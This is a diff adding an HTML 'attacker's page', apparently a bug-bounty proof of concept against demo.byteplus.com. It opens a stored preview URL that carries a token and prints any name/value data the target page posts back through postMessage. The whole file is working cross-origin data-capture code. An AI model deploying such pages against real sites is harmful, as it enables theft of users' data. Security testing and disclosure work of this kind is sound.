@@ -1,0 +1,17 @@
+<!doctype html>
+<html><head>
+<meta name="robots" content="noindex, nofollow"><meta charset="utf-8"><title>Attacker's page</title></head>
+<body style="font-family:sans-serif;padding:1em;max-width:1200px">
+<h2>Attacker's page on tanknight.blog</h2>
+<p>Security test for demo.byteplus.com, own test account only. It shows what the opened page reads and stores nothing.</p>
+<button id="open" style="font-size:1.2em;padding:.5em 1em">Open the demo</button>
+<pre id="out" style="white-space:pre-wrap;word-break:break-all;font-size:14px"></pre>
+<script>
+var stored = 'https://demo.byteplus.com/api/page-agent/preview/57cb95d9-e691-4f87-a374-38cc3a4ba4f6?t=7J6g2eVpsHUD9omdcBXHktK4LmqIDiyDdPMkRXU3zQ4&e=1798774625';
+document.getElementById('open').onclick = function () { window.open(stored, 'demo'); };
+addEventListener('message', function (e) {
+  if (e.origin !== 'https://demo.byteplus.com' || !e.data || e.data.poc !== 22390) return;
+  document.getElementById('out').textContent += 'Received from ' + e.origin + ' - ' + e.data.name + ':\n' + e.data.value + '\n\n';
+});
+</script>
+</body></html>
